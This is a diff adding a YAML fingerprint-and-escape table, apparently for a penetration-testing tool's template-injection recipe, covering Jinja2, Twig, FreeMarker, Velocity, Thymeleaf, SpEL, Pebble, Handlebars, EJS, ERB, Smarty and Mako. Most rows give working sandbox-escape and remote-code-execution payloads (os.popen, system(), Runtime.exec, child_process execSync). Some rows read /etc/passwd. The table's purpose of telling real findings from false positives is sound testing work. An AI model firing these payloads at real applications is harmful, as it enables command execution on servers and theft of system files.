@@ -1,0 +1,122 @@
+# Template engine fingerprint + escape table (METIS_MASTER_PLAN §4.5; recipe ssti).
+#
+# Send every fingerprint in the same field in one batch; the engine that
+# evaluates is the one whose expected output appears. One probe is never a
+# fingerprint: `{{7*7}}` returns 49 on Jinja2, Twig, Handlebars-with-a-helper and
+# Pebble, so the arithmetic alone decides nothing.
+#
+# Checked 2026-11-27 against vendor docs and advisories.
+table: fingerprints/template_engines
+class: ssti
+kind: fingerprint
+checked: "2026-11-27"
+note: >-
+  Thymeleaf is the corpus's most expensive false positive. A model value
+  containing ${7*7} renders literally and is NOT injection; only a dynamic view
+  name or an explicit engine.process(userString) makes it evaluate. Test the
+  template-name sink separately from the model-value sink, and record them as
+  different rows.
+source: "Jinja sandbox docs; Twig sandbox docs; FreeMarker Configurable javadoc; SimpleEvaluationContext javadoc; Smarty security API; Mako syntax docs; advisory sweeps 2026-11-27"
+rows:
+  - id: jinja2
+    when: "engine_guess == jinja2"
+    do: "{{7*7}} and {{7*'7'}} in the same field"
+    oracle: "49 and 7777777 — the string-multiply is what separates Jinja2 from Twig"
+    control: "Twig returns 49 for {{7*7}} but errors on {{7*'7'}}, so the second probe is the discriminator"
+    source: "https://jinja.palletsprojects.com/en/stable/sandbox/ (read 2026-11-27)"
+  - id: jinja2-sandbox-escape
+    when: "engine_guess == jinja2"
+    do: >-
+      {{lipsum.__globals__['os'].popen('id').read()}} and
+      {{cycler.__init__.__globals__.os.popen('id').read()}}. On <=3.1.5 also
+      try {{(''|attr('format'))('__class__')}} (CVE-2025-27516) and the
+      str.format reference trick (CVE-2024-56326).
+    oracle: "uid= output; or SecurityError naming the blocked attribute"
+    control: >-
+      {{7*7}} returns 49 while {{''.__class__}} raises SecurityError: that pair
+      proves the sandbox is on, and is the positive control for "sandbox
+      present". intercepted_binops defaults to empty, so arithmetic is
+      evaluated even inside the sandbox.
+    proves: "sandbox vs no sandbox, which changes the severity and the fix"
+    source: "GHSA-cpwx-vrp4-4pq7 (CVE-2025-27516, fixed 3.1.6); GHSA-q2x7-8rv6-6q7h (CVE-2024-56326, fixed 3.1.5)"
+  - id: twig
+    when: "engine_guess == twig"
+    do: "{{7*7}} then {{['id']|map('system')|join}} and {{'id'|filter('system')}}"
+    oracle: "49 then uid= output; or Twig\\Sandbox\\SecurityError naming the tag or filter"
+    control: "With SandboxExtension the same map('system') raises SecurityError; without it, uid output — proving the probe reaches a live filter"
+    proves: "sandbox state, and the version, because 2026's Twig bugs are inside the sandbox"
+    source: "CVE-2026-49981, CVE-2026-48805..48808, CVE-2026-47732 all <=3.26.0 (advisory sweep 2026-11-27)"
+  - id: freemarker
+    when: "engine_guess == freemarker"
+    do: "${7*7} then ${'freemarker.template.utility.Execute'?new()('id')} and the ObjectConstructor variant"
+    oracle: "49 then uid= output; or TemplateException 'Instantiating ... is not allowed'"
+    control: "On 2.3.x the default resolver is UNRESTRICTED_RESOLVER, so ?new() returns uid output — the documented positive control"
+    proves: "whether new_builtin_class_resolver was restricted, which is the whole control"
+    source: "FreeMarker Configurable javadoc: default is UNRESTRICTED_RESOLVER on 2.3.x, SAFER_RESOLVER from 2.4.0 (read 2026-11-27)"
+  - id: velocity
+    when: "engine_guess == velocity"
+    do: "#set($x=7*7)$x then $class.inspect('java.lang.Runtime').type.getRuntime().exec('id')"
+    oracle: "49 then command output; Velocity fails silently, so absence of output is not absence of evaluation"
+    control: "$class.inspect('java.lang.String') returns a class object under the default uberspector; with SecureUberspector $class is absent and the expression renders literally"
+    source: "https://velocity.apache.org/engine/2.3/user-guide.html, SecureUberspector (read 2026-11-27)"
+  - id: thymeleaf-model-value
+    when: "engine_guess == thymeleaf"
+    do: "submit ${7*7} and [[${7*7}]] as a MODEL VALUE to a normal binding: /greeting?name=${7*7}"
+    oracle: "the HTML contains the literal ${7*7} and NOT 49 — this is the expected result and it is not a finding"
+    control: "A controller that calls engine.process(userString, ctx) or resolves a view name from input turns ${7*7} into 49; without that misuse there is no sink"
+    proves: "whether the value is parsed as an expression or merely rendered — the distinction that decides the finding"
+    source: "Snyk Thymeleaf analysis 2026-04-29: 'Thymeleaf renders the value of name. It never parses it as an expression.'"
+  - id: thymeleaf-template-source
+    when: "engine_guess == thymeleaf"
+    do: "/WEB-INF/views/${7*7}.html style dynamic view names, or new[TAB] sandbox bypass on <=3.1.3.RELEASE"
+    oracle: "49 in the output, or a template-not-found error naming an evaluated name"
+    control: "The same request with a literal view name returns the normal page, proving the name is the variable"
+    source: "CVE-2026-40478 (new[TAB] sandbox bypass, <=3.1.3.RELEASE); CVE-2026-41901 (<=3.1.4.RELEASE)"
+  - id: spel
+    when: "engine_guess == spel"
+    do: "${7*7} then ${T(java.lang.Runtime).getRuntime().exec('id')} and #{T(java.lang.System).getenv()}"
+    oracle: "49 then uid output or env dump; or SpelEvaluationException EL1005E 'Type cannot be found'"
+    control: "Under StandardEvaluationContext T(java.lang.Runtime) resolves to the class; under SimpleEvaluationContext getTypeLocator raises TYPE_NOT_FOUND"
+    proves: "which evaluation context the binding path uses — the discriminator, not ${...} itself"
+    source: "SimpleEvaluationContext javadoc: excludes references to Java types, constructors and bean references (read 2026-11-27)"
+  - id: pebble
+    when: "engine_guess == pebble"
+    do: "{{7*7}} then {{ variable.getClass().forName('java.lang.Runtime') }}"
+    oracle: "49 then a class object or command output; or PebbleException naming the blocked method"
+    control: "{{7*7}} returning 49 proves evaluation; any context object exposing getClass() lets forName through"
+    proves: "Pebble has no security sandbox — the kill is not rendering untrusted templates at all"
+    source: "no Pebble security documentation exists; advisory sweep returned no hits 2026-11-27"
+  - id: handlebars
+    when: "engine_guess == handlebars"
+    do: >-
+      {{7*7}} (no arithmetic operator — expect literal unless a helper does it),
+      then the #with split constructor walk and {{__proto__}} / {{constructor}}.
+    oracle: "a function source or [object Object] rendered, or a crash with a stack trace naming Function"
+    control: "A hardened build returns undefined or empty for the #with split chain while a vulnerable one renders a function repr"
+    source: "CVE-2026-106446 (AST objects accepted by compile(), critical); CVE-2026-33937..33941; fixed 4.7.10"
+  - id: ejs
+    when: "engine_guess == ejs"
+    do: "<%= 7*7 %> then settings[view options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('id');s"
+    oracle: "49 then command output in the page, or a stack trace naming outputFunctionName"
+    control: "res.render('index', req.body) with that body executes id; pass only a named locals object and it does not"
+    source: "CVE-2022-29078 (fixed 3.1.7); CVE-2024-33883 (prototype pollution, <3.1.10)"
+  - id: erb
+    when: "engine_guess == erb"
+    do: "<%= 7*7 %> then <%= system('id') %> and <%= File.read('/etc/passwd') %>"
+    oracle: "49 then command output — there is no blocked state to observe"
+    control: "ERB is not a sandbox: <%= system('id') %> either runs or the app never renders user templates"
+    proves: "user-controlled ERB source is RCE, with no partial state to argue about"
+    source: "language fact; Ruby ERB evaluates arbitrary Ruby"
+  - id: smarty
+    when: "engine_guess == smarty"
+    do: "{7*7} then {system('id')} and {fetch url='file:///etc/passwd'}; {php} is removed in Smarty 4/5"
+    oracle: "49 then command output or file contents; or SmartyException 'not allowed by security policy'"
+    control: "With no security policy (the default) {system('id')} executes; with enableSecurity() and $php_functions=null it raises"
+    proves: "security policy is opt-in, so the absence of enableSecurity() is the finding"
+    source: "https://smarty-php.github.io/smarty/stable/api/security ($static_classes and $streams default to allow-all)"
+  - id: mako
+    when: "engine_guess == mako"
+    do: "${7*7} then <% import os %>${os.popen('id').read()} and ${self.module.cache.util.os.popen('id').read()}"
+    oracle: "49 then command output; <% %> blocks are ordinary Python with no sandbox"
+    control: "<% x=7*7 %>${x} returns 49 and an import succeeds, proving arbitrary Python"
+    source: "Mako syntax docs: 'Any arbitrary block of python can be dropped in using the <% %> tags'"
